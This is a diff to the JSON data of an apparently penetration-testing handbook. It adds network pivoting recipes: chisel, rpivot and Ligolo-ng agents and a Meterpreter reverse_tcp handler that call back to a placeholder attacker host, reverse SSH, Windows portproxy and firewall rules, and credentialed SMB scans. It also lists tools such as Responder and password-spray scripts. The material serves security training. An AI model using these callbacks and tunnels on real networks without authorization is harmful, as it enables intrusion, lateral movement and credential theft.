+         "code": "# on Kali: reverse listener that creates SOCKS4 on 127.0.0.1:<SOCKS_PORT>\npython3 server.py --server-port <REMOTE_PORT> --server-ip 0.0.0.0 --proxy-ip 127.0.0.1 --proxy-port <SOCKS_PORT>\n# on the pivot: client that dials back to Kali\npython3 client.py --server-ip <ATTACKER_IP> --server-port <REMOTE_PORT>\n# verify on Kali\nss -tlnp | grep <SOCKS_PORT>\ncurl --socks4 127.0.0.1:<SOCKS_PORT> -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\n# cleanup: stop both Python processes"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Treat rpivot as an optional reverse SOCKS4 fallback with version-dependent flags.",
+        "prereqs": "rpivot's upstream scripts are `server.py` and `client.py`; some forks still need Python 2. Check `python3 server.py --help` and `python3 client.py --help` before use. It creates SOCKS4, not SOCKS5. Not installed or run for this note. **Initiator:** the pivot connects back to Kali; the SOCKS4 listener is on **Kali**.",
+        "lookFor": "a client registration in the server output and a real HTTP status code.",
+        "decision": "mark this optional — Chisel reverse SOCKS is faster to set up and better maintained.",
+        "next": "configure proxychains with `socks4 127.0.0.1 <SOCKS_PORT>`.",
+        "mistake": "running the client on Kali and the server on the pivot — the roles are reversed; using `--socks5` against a SOCKS4 listener also fails.",
+        "evidence": "the server registration line and the proxied request."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-68",
+       "n": "68",
+       "title": "Ncat --proxy chain and cleanup",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ncat --proxy 127.0.0.1:<SOCKS_PORT> --proxy-type socks5 <INTERNAL_IP> <TARGET_PORT>\nncat --proxy 127.0.0.1:<SOCKS_PORT> --proxy-type socks5 -v <INTERNAL_IP> <TARGET_PORT>\n# cleanup: close the Ncat session"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Use Ncat's own SOCKS support for a one-off TCP check without proxychains.",
+        "prereqs": "Ncat (not OpenBSD nc) is required for `--proxy`. Not executed for this note. **Initiator:** Kali; Ncat itself makes the SOCKS connection, so no proxychains is needed.",
+        "lookFor": "a connection banner from the internal service.",
+        "decision": "one-off TCP check → Ncat `--proxy`; repeated tools → proxychains.",
+        "next": "enumerate the service.",
+        "mistake": "trying `--proxy` with OpenBSD `nc`.",
+        "evidence": "the Ncat output showing the connected address."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "tunneling-complete-practical-scenarios",
+     "title": "Complete Practical Scenarios",
+     "rawTitle": "12. Complete Practical Scenarios",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "tunneling-69",
+       "n": "69",
+       "title": "Scenario 1: Linux pivot to internal Windows machine",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# 1 [PIVOT] discover the internal network\nip -br addr\nip route\nip neigh show dev <INTERFACE>\nss -tlnp\n# 2 [KALI] start the reverse SOCKS server\nchisel server -p <LOCAL_PORT> --reverse --socks5\n# 3 [PIVOT] connect back to Kali\nchisel client <ATTACKER_IP>:<LOCAL_PORT> R:socks\n# 4 [KALI] verify reachability, then scan and enumerate the Windows host\nss -tlnp | grep 1080\ncurl --socks5 127.0.0.1:1080 -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\nproxychains4 -q nmap -Pn -sT -sV -p 445,3389 <INTERNAL_IP>\nproxychains4 -q nxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>\n# 5 [KALI] cleanup: stop the pivot client, then the Kali server"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Follow the full discovery-to-SMB sequence through a Linux chisel pivot.",
+        "prereqs": "a shell on the Linux pivot and a copy of chisel on it. This sequence was not executed against a lab; it is an ordered recipe.",
+        "lookFor": "neighbours on the internal interface, a SOCKS listener on Kali, an open 445 on `<INTERNAL_IP>`, and a valid SMB response.",
+        "decision": "no SMB response but port open → check SMB signing and credentials, not the tunnel.",
+        "next": "use the credential you found.",
+        "mistake": "skipping step 1 and guessing the internal subnet.",
+        "evidence": "the discovery output, the chisel logs, and the nxc result."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-70",
+       "n": "70",
+       "title": "Scenario 2: Windows pivot to internal network",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "windows",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": "# 1 [WINDOWS PIVOT] identify internal interfaces and routes\nGet-NetIPConfiguration | Select-Object InterfaceAlias, IPv4Address\nGet-NetRoute | Select-Object DestinationPrefix, NextHop\nGet-NetNeighbor | Select-Object IPAddress, State"
+        },
+        {
+         "lang": "cmd",
+         "code": ":: 2 [WINDOWS PIVOT, ADMIN] forward one internal port and allow Kali\nnetsh interface portproxy add v4tov4 listenport=<LOCAL_PORT> listenaddress=0.0.0.0 connectport=<TARGET_PORT> connectaddress=<INTERNAL_IP>\nnetsh advfirewall firewall add rule name=\"pivot-<LOCAL_PORT>\" dir=in action=allow protocol=TCP localport=<LOCAL_PORT> remoteip=<ATTACKER_IP>\nnetsh interface portproxy show all"
+        },
+        {
+         "lang": "bash",
+         "code": "# 3 [KALI] access the internal service directly\ncurl -v http://<PIVOT_IP>:<LOCAL_PORT>/\nnc -vz <PIVOT_IP> <LOCAL_PORT>\n# 4 [WINDOWS PIVOT, ADMIN] cleanup\nnetsh interface portproxy delete v4tov4 listenport=<LOCAL_PORT> listenaddress=0.0.0.0\nnetsh advfirewall firewall delete rule name=\"pivot-<LOCAL_PORT>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Follow the native Windows portproxy sequence to reach one internal service.",
+        "prereqs": "elevated shell on the Windows pivot; portproxy and firewall changes need local admin. Not executed for this note.",
+        "lookFor": "the rule in `show all` and a service response from Kali.",
+        "decision": "many ports needed → use the Windows Ligolo-ng agent (Step 25) instead of stacking portproxy rules.",
+        "next": "enumerate the forwarded service.",
+        "mistake": "forgetting the firewall rule or running the shell non-elevated.",
+        "evidence": "the portproxy listing and the Kali-side response."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-71",
+       "n": "71",
+       "title": "Scenario 3: SOCKS pivoting and internal enumeration",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# 1 [KALI] establish SOCKS (SSH variant shown; chisel variant is Step 16)\nssh -D <SOCKS_PORT> -N -f <USERNAME>@<PIVOT_IP>\nss -tlnp | grep <SOCKS_PORT>\n# 2 [KALI] configure proxychains entry\nprintf 'socks5 127.0.0.1 %s\\n' '<SOCKS_PORT>' | sudo tee -a /etc/proxychains4.conf\n# 3 [KALI] scan and enumerate through SOCKS\nproxychains4 -q nmap -Pn -sT -sV -p 445,3389 <INTERNAL_IP>\nproxychains4 -q nxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>\n# 4 [KALI] verify and cleanup\ncurl --socks5 127.0.0.1:<SOCKS_PORT> -s -o /dev/null -w \"%{http_code}\\n\" http://<INTERNAL_IP>/\nfuser -k <SOCKS_PORT>/tcp"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Establish SOCKS, configure proxychains and enumerate the internal host in order.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "a listening SOCKS port, open TCP ports, and a valid SMB response.",
+        "decision": "tool ignores proxychains → switch to Ligolo-ng (Scenario 4).",
+        "next": "act on the credentials or hosts found.",
+        "mistake": "using `-sS` or omitting `-Pn`.",
+        "evidence": "the nmap and nxc output with the proxy config line."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-72",
+       "n": "72",
+       "title": "Scenario 4: Full subnet pivoting with Ligolo-ng",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# 1 [KALI] start the proxy\n./proxy -l 0.0.0.0 -p <LOCAL_PORT> --autocert\n# 2 [PIVOT] connect the agent back to Kali\n./agent -connect <ATTACKER_IP>:<LOCAL_PORT> -ignore-cert\n# 3 [KALI, proxy console] select the session, create the TUN, add the route, start forwarding\nsession\n# choose the listed agent number\ninterface_create --name <INTERFACE>\nroute_add --name <INTERFACE> --route <INTERNAL_SUBNET>\ntunnel_start --tun <INTERFACE>\n# 4 [KALI, shell] verify the route\nip route get <INTERNAL_IP>\n# 5 [KALI] enumerate with no proxychains prefix\nnmap -Pn -sT -p 445,3389 <INTERNAL_IP>\nnxc smb <INTERNAL_IP> -u <USERNAME> -p <PASSWORD>\n# 6 [KALI, proxy console] cleanup\nroute_del --route <INTERNAL_SUBNET>\ntunnel_stop\nifdel --name <INTERFACE>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Build a TUN route with Ligolo-ng and enumerate the subnet with direct tools.",
+        "prereqs": "root on Kali for the TUN and route, and a deployed agent on a Linux or Windows pivot. Not executed for this note.",
+        "lookFor": "a TUN interface, a route via `<INTERFACE>`, and direct tool access to the internal host.",
+        "decision": "nmap works directly but another tool fails → that tool bypasses the system route; use SOCKS for it.",
+        "next": "continue enumeration across the subnet.",
+        "mistake": "forgetting `route_add` and blaming the TUN when no traffic flows.",
+        "evidence": "the interface creation, route output, and enumeration results."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-73",
+       "n": "73",
+       "title": "Scenario 5: Meterpreter pivoting",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# 1 [KALI] handler, then a Meterpreter session on the pivot (Steps 51)\nmsfconsole -q\nuse exploit/multi/handler\nset PAYLOAD windows/meterpreter/reverse_tcp\nset LHOST <ATTACKER_IP>\nset LPORT <LOCAL_PORT>\nrun\n# 2 [METERPRETER] one port with portfwd on a port distinct from the callback listener\nportfwd add -l <REMOTE_PORT> -p <TARGET_PORT> -r <INTERNAL_IP>\nportfwd list\n# 3 [METERPRETER] whole subnet with autoroute\nrun autoroute -s <INTERNAL_SUBNET>\nrun autoroute -p\n# 4 [KALI shell] access the forwarded port and scan via proxychains after Step 55\ncurl -v http://127.0.0.1:<REMOTE_PORT>/\nproxychains4 -q nmap -Pn -sT -p <TARGET_PORT> <INTERNAL_IP>\n# 5 [METERPRETER] cleanup\nportfwd delete -l <REMOTE_PORT>\nroute delete <INTERNAL_SUBNET> 1"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Combine portfwd, autoroute and SOCKS from an existing Meterpreter session.",
+        "prereqs": "Access to the stated execution context and the tool shown in the command block; no extra privilege is required for the listed flags.",
+        "lookFor": "the portfwd entry, the autoroute entry, and a service response on Kali.",
+        "decision": "**portfwd** forwards one TCP port and works for tools outside Metasploit; **autoroute** teaches Metasploit modules a subnet and does nothing for external tools. Use both when needed.",
+        "next": "compare with a SOCKS module (Step 55) for non-Metasploit tools.",
+        "mistake": "expecting autoroute to make `curl` work outside msfconsole.",
+        "evidence": "both listings and the internal response."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "tunneling-74",
+       "n": "74",
+       "title": "Scenario 6: Reverse port forwarding from a restricted pivot",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "pivot",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# 1 [PIVOT] start the reverse SSH tunnel; the listener appears on Kali\nssh -N -R <REMOTE_PORT>:<INTERNAL_IP>:<TARGET_PORT> <USERNAME>@<ATTACKER_IP>\n# 2 [KALI] verify the port now exists locally\nss -tlnp | grep <REMOTE_PORT>\ncurl -v http://127.0.0.1:<REMOTE_PORT>/\n# 3 alternative [KALI] chisel reverse server, [PIVOT] client\nchisel server -p <LOCAL_PORT> --reverse\nchisel client <ATTACKER_IP>:<LOCAL_PORT> R:<REMOTE_PORT>:<INTERNAL_IP>:<TARGET_PORT>\n# 4 [KALI] cleanup: close sessions and fuser -k <REMOTE_PORT>/tcp"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Use reverse SSH or chisel when the pivot can dial out but cannot accept inbound.",
+        "prereqs": "inbound connections to the pivot are blocked, but it can reach Kali on one TCP port. Not executed for this note. **Initiator:** the pivot; all usable listeners are on **Kali**.",
+        "lookFor": "a local listener on Kali and a response from the internal service behind the pivot.",
+        "decision": "SSH available → reverse `-R`; no SSH → chisel reverse. Both need outbound TCP from the pivot.",
+        "next": "enumerate the service directly from Kali.",
+        "mistake": "running the SSH client on Kali, which creates a forward in the wrong direction.",
+        "evidence": "the listener check and the service response."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
        ]
       }
      ],
@@ -13894,7 +16616,7 @@
     {
      "id": "tunneling-troubleshooting",
      "title": "Troubleshooting",
-     "rawTitle": "F. Troubleshooting",
+     "rawTitle": "13. Troubleshooting",
      "blocks": [
       {
        "type": "table",
@@ -13907,7 +16629,12 @@
         [
          "`connection refused` on the listener",
          "Service bound to 127.0.0.1",
-         "Rebind to 0.0.0.0 or use `-L`"
+         "Rebind to 0.0.0.0 or use `ssh -L`"
+        ],
+        [
+         "Tunnel connects but tools time out",
+         "Pivot cannot reach the target, or wrong bind address",
+         "Test from the pivot itself first (`nc -vz <INTERNAL_IP> <TARGET_PORT>`)"
         ],
         [
          "proxychains: `connection timed out`",
@@ -13927,12 +16654,22 @@
         [
          "`-R` listener only local to pivot",
          "`GatewayPorts no`",
-         "Use chisel or `0.0.0.0:` if permitted"
+         "Use chisel or `0.0.0.0:` if the server permits"
         ],
         [
          "chisel `R:` rejected",
          "Server lacks `--reverse`",
          "Restart with the flag"
+        ],
+        [
+         "Ligolo-ng TUN permission denied",
+         "Proxy not root / no CAP_NET_ADMIN",
+         "Run `proxy` with `sudo`"
+        ],
+        [
+         "Ligolo-ng route present but no traffic",
+         "`route_add` or `tunnel_start` missing in the console",
+         "Run `route_add --name <INTERFACE> --route <INTERNAL_SUBNET>` and `tunnel_start --tun <INTERFACE>`"
         ],
         [
          "sshuttle exits immediately",
@@ -13941,8 +16678,28 @@
         ],
         [
          "netsh rule works locally only",
-         "Firewall rule missing",
-         "Add the inbound rule"
+         "Firewall rule missing or non-elevated shell",
+         "Add the inbound rule from an admin prompt"
+        ],
+        [
+         "DNAT opens then stalls",
+         "No SNAT/MASQUERADE for return traffic",
+         "Add Step 48"
+        ],
+        [
+         "Tool ignores proxychains",
+         "Static binary / Go binary ignores LD_PRELOAD",
+         "Use Ligolo-ng TUN"
+        ],
+        [
+         "Ncat `--proxy` unknown option",
+         "Using OpenBSD nc",
+         "Use Ncat"
+        ],
+        [
+         "Netcat `-e` rejected",
+         "OpenBSD nc has no -e",
+         "Use traditional nc or ncat"
         ]
        ]
       }
@@ -13950,54 +16707,148 @@
      "tables": []
     },
     {
-     "id": "tunneling-evidence-to-preserve",
-     "title": "Evidence to preserve",
-     "rawTitle": "G. Evidence to preserve",
+     "id": "tunneling-cleanup-and-rollback",
+     "title": "Cleanup and Rollback",
+     "rawTitle": "14. Cleanup and Rollback",
      "blocks": [
       {
-       "type": "ul",
-       "items": [
-        "The tunnel command on both ends (server and client).",
-        "Proof of reachability from the pivot (`curl`, `nc -vz`) **and** through the tunnel from Kali.",
-        "The proxy config line you added, and the exact proxied command.",
-        "Which host is the pivot, and which network it opened."
+       "type": "step",
+       "id": "tunneling-75",
+       "n": "75",
+       "title": "Consolidated tunnel and route cleanup",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# [Kali] SOCKS and port listeners\nfuser -k <SOCKS_PORT>/tcp\nfuser -k <LOCAL_PORT>/tcp\n# [Kali] Ligolo-ng console: route_del --route <INTERNAL_SUBNET>; tunnel_stop; ifdel --name <INTERFACE>\n# manual kernel-route alternative only if you added one by hand:\nsudo ip route del <INTERNAL_SUBNET> dev <INTERFACE>\nsudo ip link set <INTERFACE> down\n# [Linux pivot] forwarding and NAT\nsudo iptables -t nat -D PREROUTING -d <PIVOT_IP> -p tcp --dport <LOCAL_PORT> -j DNAT --to-destination <INTERNAL_IP>:<TARGET_PORT>\nsudo iptables -t nat -D POSTROUTING -o <INTERFACE> -j MASQUERADE\nsudo sysctl -w net.ipv4.ip_forward=0"
+        },
+        {
+         "lang": "cmd",
+         "code": ":: [Windows pivot] portproxy and firewall\nnetsh interface portproxy delete v4tov4 listenport=<LOCAL_PORT> listenaddress=0.0.0.0\nnetsh advfirewall firewall delete rule name=\"pivot-<LOCAL_PORT>\""
+        },
+        {
+         "lang": "powershell",
+         "code": "Get-NetRoute -DestinationPrefix <INTERNAL_SUBNET> | Remove-NetRoute -Confirm:$false"
+        },
+        {
+         "lang": "bash",
+         "code": "# [Kali] Metasploit and proxychains config\n# in msfconsole: portfwd delete -l <REMOTE_PORT>; route delete <INTERNAL_SUBNET> 1; jobs -K\nsudo mv /etc/proxychains4.conf.bak /etc/proxychains4.conf"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "purpose": "Remove listeners, routes, firewall rules and configs from every machine that owns them.",
+        "prereqs": "run each line on the machine that owns the object. This checklist prevents a dead pivot from continuing to attract traffic.",
+        "lookFor": "empty listings from `ss`, `ip route`, `netsh interface portproxy show all`, `portfwd list`.",
+        "decision": "remove the route before stopping the agent — otherwise traffic blackholes through a dead interface.",
+        "next": "record what you removed in your machine notes.",
+        "mistake": "stopping the tunnel but leaving a static route or firewall rule behind.",
+        "evidence": "the empty listings after cleanup."
+       },
+       "notes": "",
+       "tables": [],
+       "service": "pivoting",
+       "tags": [
+        "pivoting"
        ]
       }
      ],
      "tables": []
     },
     {
-     "id": "tunneling-references",
-     "title": "References",
-     "rawTitle": "I. References",
+     "id": "tunneling-quick-reference-table",
+     "title": "Quick Reference Table",
+     "rawTitle": "15. Quick Reference Table",
      "blocks": [
       {
-       "type": "ul",
-       "items": [
-        "chisel: [https://github.com/jpillora/chisel](https://github.com/jpillora/chisel)",
-        "sshuttle: [https://github.com/sshuttle/sshuttle](https://github.com/sshuttle/sshuttle)",
-        "proxychains-ng: [https://github.com/rofl0r/proxychains-ng](https://github.com/rofl0r/proxychains-ng)",
-        "OpenSSH `ssh_config`: [https://man.openbsd.org/ssh\\_config](https://man.openbsd.org/ssh_config)"
+       "type": "table",
+       "headers": [
+        "Need",
+        "First choice",
+        "Alternative",
+        "Listener side",
+        "Privileges"
+       ],
+       "rows": [
+        [
+         "One internal TCP port",
+         "`ssh -L <LOCAL_PORT>:<INTERNAL_IP>:<TARGET_PORT> <USERNAME>@<PIVOT_IP>`",
+         "socat / portfwd",
+         "Kali",
+         "user"
+        ],
+        [
+         "Expose a Kali service inside",
+         "`ssh -R <REMOTE_PORT>:127.0.0.1:<LOCAL_PORT> <USERNAME>@<PIVOT_IP>`",
+         "chisel reverse",
+         "pivot",
+         "user"
+        ],
+        [
+         "SOCKS for many TCP hosts",
+         "`ssh -D <SOCKS_PORT> -N -f <USERNAME>@<PIVOT_IP>`",
+         "chisel reverse SOCKS",
+         "Kali",
+         "user"
+        ],
+        [
+         "No SSH, outbound only",
+         "`chisel client <ATTACKER_IP>:<LOCAL_PORT> R:socks`",
+         "rpivot",
+         "Kali",
+         "user"
+        ],
+        [
+         "Whole subnet, all tools",
+         "Ligolo-ng `route_add --name <INTERFACE> --route <INTERNAL_SUBNET>` + `tunnel_start`",
+         "sshuttle",
+         "Kali TUN",
+         "root"
+        ],
+        [
+         "Windows pivot, no binary",
+         "`netsh interface portproxy`",
+         "Plink reverse",
+         "pivot",
+         "admin"
+        ],
+        [
+         "Meterpreter already open",
+         "`portfwd` for a port; `autoroute` for a subnet",
+         "SOCKS module",
+         "Kali",
+         "user"
+        ],
+        [
+         "Native relay, one port",
+         "`socat TCP-LISTEN:<LOCAL_PORT>,fork TCP:<INTERNAL_IP>:<TARGET_PORT>`",
+         "Ncat",
+         "chosen side",
+         "user"
+        ],
+        [
+         "UDP required",
+         "Ligolo-ng TUN",
+         "sshuttle",
+         "kernel route",
+         "root"
+        ]
        ]
-      }
-     ],
-     "tables": []
-    },
-    {
-     "id": "tunneling-verification-note",
-     "title": "Verification note",
-     "rawTitle": "J. Verification note",
-     "blocks": [
+      },
       {
-       "type": "p",
-       "text": "`ssh`, `chisel`, `socat` and `proxychains4` are installed here and their flags were checked against local help, so those steps are **Syntax Checked**. `sshuttle` and `sshpass` are not installed, and the double-pivot and Windows `netsh` steps were not executed against live hosts, so they are **Documented** or **Documented**. No step is **Lab Tested**."
+       "type": "quote",
+       "text": "**Verification note:** `ip`, `ss`, `ssh`, `socat`, `chisel`, `nc` and `proxychains4` flags were checked against the build host where available; those steps are **Syntax Checked**. Ligolo-ng, FRP, gost, rpivot, sshuttle, Plink, Windows `netsh`, Metasploit and the scenario sequences were authored from standard documented usage and are **Documented**, **Conditional** or **Environment Dependent** as marked. No step claims a live lab run (**Lab Tested**). Tunnel establishment alone is never treated as proof of internal connectivity — verify from the pivot and then through the tunnel."
       }
      ],
      "tables": []
     }
    ],
-   "stepCount": 11,
-   "commandCount": 11
+   "stepCount": 75,
+   "commandCount": 97
   },
   {
    "id": "4011e51238b581e089f0d5627050ff81",
@@ -17392,17 +20243,17 @@
         [
          "Syntax Checked",
          "Flags and quoting checked against the tool installed on the build host; no target was contacted.",
-         "241"
+         "257"
         ],
         [
          "Environment Dependent",
          "Correct only where a specific tool, tool version or host configuration exists — the Prerequisites line names it.",
-         "8"
+         "11"
         ],
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "72"
+         "130"
         ]
        ]
       },
@@ -17466,6 +20317,15 @@
          "Active Directory"
         ],
         [
+         "**fping**",
+         "`fping`",
+         "fping; `sudo apt install fping`",
+         "Kali / Linux",
+         "user",
+         "ICMP is frequently filtered; a negative sweep is not proof a host is down. Verify with a TCP scan.",
+         "Nmap"
+        ],
+        [
          "**ipmitool**",
          "`ipmitool`",
          "ipmitool; `sudo apt install ipmitool`",
@@ -17499,7 +20359,7 @@
          "Kali / Linux",
          "user; root for -sS, -sU, -O and most NSE scripts",
          "Checked on 7.99. --script names must exist in /usr/share/nmap/scripts.",
-         "Nmap, SMB, FTP, DNS, HTTP & HTTPS, SSH, Other Services, Active Directory, Troubleshooting"
+         "Nmap, SMB, FTP, DNS, HTTP & HTTPS, SSH, Other Services, Active Directory, Tunneling & Pivoting, Troubleshooting"
         ],
         [
          "**onesixtyone**",
@@ -17592,7 +20452,7 @@
          "Kali / Linux",
          "user; admin on the target for Pwn3d!",
          "Checked on 1.5.1. CrackMapExec (cme) is deprecated but still installs and takes the same arguments; prefer nxc.",
-         "SMB, Active Directory, Bleeding Edge Vulnerabilities, BloodHound, Post-Exploitation & Lateral Movement, Passwords & Hashes, Shells & File Transfer"
+         "SMB, Active Directory, Bleeding Edge Vulnerabilities, BloodHound, Post-Exploitation & Lateral Movement, Passwords & Hashes, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**rpcclient**",
@@ -17619,6 +20479,15 @@
          "Kali / Linux",
          "user",
          "Checked on 1.10.7. Empty -u/-p is a null session.",
+         "SMB"
+        ],
+        [
+         "**Snaffler**",
+         "`Snaffler.exe`",
+         "GitHub: shad0wf0x/Snaffler; `download Snaffler.exe onto the Windows host`",
+         "Windows",
+         "user with read access to the shares",
+         "Frequently flagged by AV/EDR; hits need manual triage. Not installed or run for this project.",
          "SMB"
         ]
        ]
@@ -17722,6 +20591,33 @@
          "user (no credential needed)",
          "Ships as an example script inside Impacket; some packages install impacket-PetitPotam instead. Not present on the audit host.",
          "Bleeding Edge Vulnerabilities"
+        ],
+        [
+         "**PowerView**",
+         "`PowerView.ps1`",
+         "GitHub: PowerShellMafia/PowerSploit (Recon); `download PowerView.ps1 onto the Windows host and Import-Module it`",
+         "Windows (PowerShell)",
+         "domain user",
+         "Execution policy and AMSI can block import; LAPS functions require delegated read rights. Not run for this project.",
+         "Active Directory"
+        ],
+        [
+         "**setspn**",
+         "`setspn`",
+         "Windows Server AD DS tools (RSAT); `built in on domain controllers / RSAT workstations`",
+         "Windows",
+         "domain user for queries; admin to register SPNs",
+         "Querying SPNs needs no elevation; modifying them does. Run from a domain-joined host.",
+         "Active Directory"
+        ],
+        [
+         "**windapsearch**",
+         "`windapsearch.py`",
+         "GitHub: ropnop/windapsearch; `git clone https://github.com/ropnop/windapsearch && pip3 install -r requirements.txt`",
+         "Kali / Linux",
+         "user with a domain account",
+         "Needs a source checkout, not a distro package; the DC must resolve before querying. Not installed or run for this project.",
+         "Active Directory"
         ]
        ]
       }
@@ -17751,7 +20647,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "FTP, HTTP & HTTPS, Directory & Virtual Host Enumeration, Shells & File Transfer, Troubleshooting"
+         "FTP, HTTP & HTTPS, Directory & Virtual Host Enumeration, Shells & File Transfer, Tunneling & Pivoting, Troubleshooting"
         ],
         [
          "**feroxbuster**",
@@ -17883,6 +20779,15 @@
        ],
        "rows": [
         [
+         "**DomainPasswordSpray**",
+         "`Invoke-DomainPasswordSpray`",
+         "GitHub: dafthack/DomainPasswordSpray; `download DomainPasswordSpray.ps1 onto the Windows host and Import-Module it`",
+         "Windows (PowerShell)",
+         "domain user",
+         "Uses one password per user; read the lockout policy first. Not installed or run for this project.",
+         "Active Directory"
+        ],
+        [
          "**hashcat**",
          "`hashcat`",
          "hashcat + hashcat-data; `sudo apt install hashcat hashcat-data`",
@@ -17910,6 +20815,15 @@
          "Passwords & Hashes"
         ],
         [
+         "**Inveigh**",
+         "`Invoke-Inveigh`",
+         "GitHub: Kevin-Robertson/Inveigh; `download Inveigh.ps1 onto the Windows host and Import-Module it`",
+         "Windows (PowerShell)",
+         "user; local admin for some capture modes",
+         "Execution policy and AMSI can block the script; Get-Inveigh reads the captured challenges. Not installed or run for this project.",
+         "Passwords & Hashes"
+        ],
+        [
          "**John the Ripper**",
          "`john`",
          "john (jumbo build); `sudo apt install john`",
@@ -17917,6 +20831,15 @@
          "user",
          "Needs the jumbo build for --format=NT and most hash formats; the core build supports far less.",
          "SSH, Passwords & Hashes"
+        ],
+        [
+         "**Responder**",
+         "`responder`",
+         "responder; `sudo apt install responder`",
+         "Kali / Linux",
+         "root for raw sockets and the rogue servers",
+         "Must listen on the same broadcast domain as the victims; LLMNR/NBT-NS poisoning is noisy and needs written scope.",
+         "Passwords & Hashes"
         ],
         [
          "**ssh2john**",
@@ -17976,6 +20899,15 @@
          "Other Services"
         ],
         [
+         "**FRP**",
+         "`frps`",
+         "GitHub: fatedier/frp releases; `download matching frps and frpc binaries for both hosts`",
+         "Kali / Linux server; cross-platform client",
+         "user",
+         "v2 TOML config is shown; v1 used INI. Both ends must run the same major version. Not run for this project.",
+         "Tunneling & Pivoting"
+        ],
+        [
          "**ftp (client)**",
          "`ftp`",
          "ftp (Debian/Kali) or inetutils-ftp; `sudo apt install ftp`",
@@ -17983,6 +20915,42 @@
          "user",
          "-p enables passive mode (not \"port\"). Interactive only, so it needs a TTY.",
          "FTP"
+        ],
+        [
+         "**fuser**",
+         "`fuser`",
+         "psmisc; `sudo apt install psmisc`",
+         "Kali / Linux",
+         "user for own processes; root for other users' processes",
+         "Kills by port; identify the PID before killing on a shared machine.",
+         "Tunneling & Pivoting"
+        ],
+        [
+         "**gost**",
+         "`gost`",
+         "GitHub: go-gost/gost; `download the release binary for your architecture`",
+         "Kali / Linux",
+         "user for unprivileged ports",
+         "v3 flags are shown; v2 uses a different command syntax. Not installed or run for this project.",
+         "Tunneling & Pivoting"
+        ],
+        [
+         "**ip**",
+         "`ip`",
+         "iproute2; `sudo apt install iproute2`",
+         "Kali / Linux",
+         "user for show; root for link and route changes",
+         "Flags checked against the build host; prefer ip over ifconfig/route on Linux.",
+         "Nmap, Tunneling & Pivoting, Exploit Research & Payload Handling, Exam Execution & Reporting, Troubleshooting"
+        ],
+        [
+         "**iptables**",
+         "`iptables`",
+         "iptables; `sudo apt install iptables`",
+         "Kali / Linux",
+         "root",
+         "nft-based hosts may use nft instead; rules shown are runtime-only. Not applied to a live host for this project.",
+         "Tunneling & Pivoting"
         ],
         [
          "**lftp**",
@@ -17994,13 +20962,22 @@
          "FTP"
         ],
         [
+         "**Ligolo-ng**",
+         "`proxy`",
+         "GitHub: nicocha30/ligolo-ng releases; `download proxy and agent, then chmod +x both binaries`",
